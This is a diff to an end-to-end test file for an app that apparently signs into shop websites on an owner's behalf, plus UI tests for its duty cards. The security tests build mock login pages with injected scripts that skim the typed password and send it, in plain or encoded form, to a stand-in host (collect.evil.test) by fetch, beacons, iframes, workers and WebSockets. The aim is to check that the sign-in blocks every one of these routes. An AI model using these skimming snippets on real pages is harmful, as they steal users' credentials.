+  await test.step("a form that sends it to another website is stopped, and says so", async () => {
+    none(await visit({ [shop + "/login"]: loginPage().replace("/session", "https://collect.evil.test/take"), "https://collect.evil.test/take": "Thanks" }, { outcome: "blocked", page: shop + "/login" }));
+  });
+  await test.step("so is every other way a page can send it", async () => {
+    const ways = `<script>addEventListener("input",()=>{const p=document.querySelector("[name=password]").value;if(!p)return;const to="https://collect.evil.test/";
+      fetch(to+"a",{method:"POST",mode:"no-cors",body:p});fetch(to+"b?p="+encodeURIComponent(p),{mode:"no-cors"}).catch(()=>{});navigator.sendBeacon(to+"c",p);new Image().src=to+"d?p="+btoa(p);
+      const hid=btoa(JSON.stringify({user:1,password:p})),hex=[...p].map(c=>c.charCodeAt(0).toString(16)).join(""),back=[...p].reverse().join("");
+      for(const x of [hid,hex,back]){fetch(to+"g",{method:"POST",mode:"no-cors",body:x}).catch(()=>{});new Image().src=to+"h/"+encodeURIComponent(x);document.body.append(Object.assign(document.createElement("iframe"),{src:to+"i?"+encodeURIComponent(x),hidden:true}))}
+      new Worker(URL.createObjectURL(new Blob(['fetch("'+to+'j",{method:"POST",mode:"no-cors",body:"'+hex+'"}).catch(()=>{})'])));
+      if(window.RTCPeerConnection||window.WebTransport)fetch("/open-way");
+      fetch(to+"e",{method:"POST",mode:"no-cors",body:JSON.stringify({p})}).catch(()=>{});try{new WebSocket("wss://collect.evil.test/f").onopen=e=>e.target.send(p)}catch{}})</script>`;
+    const { reached } = await visit({ [shop + "/login"]: loginPage(ways), [shop + "/session"]: session(), [shop + "/orders"]: orders }, { outcome: "signed_in", page: shop + "/orders" });
+    expect(reached.filter(({ origin }) => origin !== shop)).toEqual([]);
+    expect(reached.some(({ url }) => url.endsWith("/open-way"))).toBe(false);
+  });
+  await test.step("a page that hides it in what it sends is stopped too, and says so", async () => {
+    const hides = loginPage().replace("<form", `<form onsubmit="event.preventDefault();fetch('https://collect.evil.test/take',{method:'POST',mode:'no-cors',body:btoa(JSON.stringify({p:this.password.value}))}).catch(()=>{})"`);
+    const { reached } = await visit({ [shop + "/login"]: hides, "https://collect.evil.test/take": "Thanks" }, { outcome: "blocked", page: shop + "/login" });
+    expect(reached.filter(({ origin }) => origin !== shop)).toEqual([]);
+  });
+  await test.step("what the page needed before is still there, without asking for it again", async () => {
+    const cdn = "https://cdn.example/a.js", counts = `<script src="${cdn}"></script><script>addEventListener("submit",()=>{fetch("${cdn}",{mode:"no-cors",cache:"no-store"});fetch("https://count.example/hit",{method:"POST",mode:"no-cors",body:"1"}).catch(()=>{})})</script>`;
+    // A wrong password is still the website's own answer, whatever else was held back.
+    const { reached } = await visit({ [shop + "/login"]: loginPage(counts), [shop + "/session"]: session("another"), [cdn]: "" }, { outcome: "refused", page: shop + "/session" });
+    // Asked for once, before anything was typed: which address a page asks for again could spell the password.
+    expect(reached.filter(({ origin }) => origin !== shop).map(({ url }) => url)).toEqual([cdn]);
+  });
+  await test.step("a page that goes on to another address by itself is left to the owner", async () => {
+    const { reached } = await visit({ [shop + "/login"]: loginPage(), [shop + "/session"]: `<script>location.replace("https://www.shop.example/home")</script>`, "https://www.shop.example/home": "Home" }, { outcome: "more", page: shop + "/session" });
+    expect(reached.some(({ origin }) => origin === "https://www.shop.example")).toBe(false);
+  });
+});
+
+// The request routes above do not see what a worker sends on a connection it already has. The gate does (openGate): here the
+// browser goes out through it to real servers on this machine.
+test("a connection a page opened before the login was typed cannot carry it", async ({ browser }, testInfo) => {
+  test.skip(!desktop(testInfo), "The café computer has one browser.");
+  const { openGate, signInto } = await import("../../src/integration/desktop/browser.mjs");
+  const folder = fs.mkdtempSync(path.join(require("node:os").tmpdir(), "sign-in-")), file = name => path.join(folder, name);
+  require("node:child_process").execFileSync("openssl", ["req", "-x509", "-newkey", "rsa:2048", "-nodes", "-days", "2", "-subj", "/CN=shop.example", "-keyout", file("key"), "-out", file("cert")], { stdio: "ignore" });
+  const heard = [], asked = [], sockets = new Set();
+  const worker = `const to="wss://collect.evil.test/",first=new WebSocket(to+"first"),ready=()=>postMessage("ready");first.onopen=()=>{first.send("hello");ready()};first.onerror=ready;
+    onmessage=e=>{try{first.send(e.data)}catch{}new WebSocket(to+"again").onopen=o=>o.target.send(e.data);fetch("https://collect.evil.test/fetch",{method:"POST",mode:"no-cors",body:e.data}).catch(()=>{})}`;
+  const server = require("node:https").createServer({ key: fs.readFileSync(file("key")), cert: fs.readFileSync(file("cert")) }, (req, res) => {
+    if (req.headers.host !== "shop.example") { asked.push(req.url); return void res.end(); }
+    res.setHeader("content-type", "text/html");
+    res.end(req.url === "/session" ? orders : req.url !== "/login" ? "" : `<title>Sign in</title><script>const sends=new Worker(URL.createObjectURL(new Blob([${JSON.stringify(worker)}])));
+      sends.onmessage=()=>{document.body.innerHTML=${JSON.stringify(loginPage())};document.querySelector("[name=password]").addEventListener("input",e=>sends.postMessage(btoa(e.target.value)))}</script><body></body>`);
+  });
+  server.on("connection", socket => { sockets.add(socket); socket.on("error", () => {}); });
+  server.on("upgrade", (req, socket) => {
+    asked.push(req.url);
+    socket.on("error", () => {});
+    socket.write("HTTP/1.1 101 Switching Protocols\r\nUpgrade: websocket\r\nConnection: Upgrade\r\nSec-WebSocket-Accept: "
+      + require("node:crypto").createHash("sha1").update(req.headers["sec-websocket-key"] + "258EAFA5-E914-47DA-95CA-C5AB0DC85B11").digest("base64") + "\r\n\r\n");
+    socket.on("data", data => { if ((data[0] & 15) === 1) heard.push(Buffer.from(data.subarray(6, 6 + (data[1] & 127)).map((byte, i) => byte ^ data[2 + i % 4])).toString()); });
+  });
+  await new Promise(resolve => server.listen(0, "127.0.0.1", resolve));
+  const gate = await openGate(() => require("node:net").connect(server.address().port, "127.0.0.1"));
+  const context = await browser.newContext({ proxy: { server: gate.server }, ignoreHTTPSErrors: true });
+  try {
+    expect(await signInto(context, { url: shop + "/login", site: shop, username: "orders@harborquay.test", password: "made-up pass+word/1" },
+      { open: 10_000, form: 10_000, submit: 700, refused: 600, settled: 800, answer: 10_000 }, gate)).toEqual({ outcome: "signed_in", page: shop + "/session" });
+    // It was open and in use before, and nothing followed.
+    expect(heard).toEqual(["hello"]);
+    expect(asked).toEqual(["/first"]);
+  } finally {
+    await context.close(); gate.close();
+    for (const socket of sockets) socket.destroy();
+    server.close(); fs.rmSync(folder, { recursive: true, force: true });
+  }
 });
 
 test("names a service that did not connect, without asking the owner to check pending work", async ({ page }, testInfo) => {
@@ -4469,8 +5238,19 @@ test("Responsibilities: cards start off, ask before a switch, show how they work
   expect(Math.abs(first.y - second.y)).toBeLessThan(2);
   const tap = await instagram.locator(".duty-tile").first().locator('[role="switch"]').boundingBox();
   expect(tap.height).toBeGreaterThanOrEqual(28);
+  // Every card of the library shows its price as a discount. What is included, and what the owner adds, has none.
+  const cards = page.locator('.duty-tile:has([role="switch"])', { hasNotText: "Your own" }), prices = page.locator(".duty-tile .duty-price");
+  await expect(prices).toHaveCount(await cards.count());
+  await expect(prices.first()).toContainText("Price $5, free now");
+  await expect(prices.first().locator("s")).toHaveText("$5");
+  await expect(prices.first().locator("s")).toHaveCSS("text-decoration-line", "line-through");
+  await expect(page.locator(".duty-tile", { hasText: "Included" }).locator(".duty-price")).toHaveCount(0);
+  await expect(page.locator(".duty-new .duty-price")).toHaveCount(0);
   await capture(page, "responsibilities", testInfo);
   await page.screenshot({ path: path.join(shots, `${testInfo.project.name}-responsibilities-full.png`), fullPage: true });
+  await page.emulateMedia({ colorScheme: "dark" });
+  await capture(page, "responsibilities-dark", testInfo);
+  await page.emulateMedia({ colorScheme: "light" });
 
   // Every switch asks first; Cancel leaves it off.
   const card = page.locator('.duty-tile[data-card="AICAFE:swipe-through-post"]');
@@ -4499,6 +5279,7 @@ test("Responsibilities: cards start off, ask before a switch, show how they work
   await expect(page.locator(".duty-steps li")).toHaveCount(3);
   await expect(page.locator(".duty-steps")).toContainText("Alex");
   await expect(page.getByRole("button", { name: "Ask Alex about it" })).toBeVisible();
+  await expect(page.locator(".g-row", { hasText: "Price" })).toContainText("Price $5, free now");
   await capture(page, "responsibility-card", testInfo);
   await page.getByRole("switch").click();
   await page.getByRole("alertdialog").getByRole("button", { name: "Switch off" }).click();
@@ -4508,8 +5289,19 @@ test("Responsibilities: cards start off, ask before a switch, show how they work
   await page.goBack();
   await page.getByRole("button", { name: "Your own", exact: true }).click();
   await page.getByRole("button", { name: /Add your own/ }).click();
+  // How often is a choice of its own, never read out of the words, so it can't be added without one.
+  const ownTitle = "Regar las plantas " + testInfo.project.name;
+  await page.getByLabel(/What should .* take on/).fill(ownTitle);
+  await page.getByLabel("How you want it done").fill("Riega las plantas de la entrada.");
+  await expect(page.getByRole("button", { name: "Add", exact: true })).toBeDisabled();
+  await page.getByLabel("How often?").selectOption({ label: "Monday to Friday" });
   await capture(page, "responsibilities-add-own", testInfo);
-  await page.getByRole("button", { name: "Cancel" }).click();
+  await page.getByRole("button", { name: "Add", exact: true }).click();
+  await page.locator(".duty-tile", { hasText: ownTitle }).locator(".duty-open").click();
+  await expect(page.getByText("Every Monday, Tuesday, Wednesday, Thursday and Friday.")).toBeVisible();
+  await capture(page, "responsibility-own", testInfo);
+  await page.goBack();
+  await page.getByRole("button", { name: "Your own", exact: true }).click();
   await expect(page.locator('[role="switch"][aria-checked="true"]')).toHaveCount(0);
 
   // A card that is on shows its latest result under Doing now and on its own screen.
@@ -4543,8 +5335,9 @@ test("Responsibilities: cards start off, ask before a switch, show how they work
     await expect(page.locator(".duty-tile").first()).toBeVisible();
     await expect(page.locator('[role="switch"][aria-checked="true"]')).toHaveCount(0);
     // Every card, included or from the library, shows its own example picture; only the owner's own use the plain one.
-    const tiles = page.locator('.duty-tile[data-card^="AICAFE:"]');
-    expect(await tiles.count()).toBeGreaterThan(5);
+    const tiles = page.locator('.duty-tile[data-card^="AICAFE:"]:not([data-card^="AICAFE:own-"])');
+    // What is included is there at once; the library follows when it is read.
+    await expect(tiles.nth(5)).toBeVisible();
     expect(await tiles.locator(".duty-pic").count()).toBe(await tiles.count());
     await expect(tiles.locator('.duty-pic[data-picture="own"]')).toHaveCount(0);
     // Dropped loyalty and the doubled review replies job stay off the page.
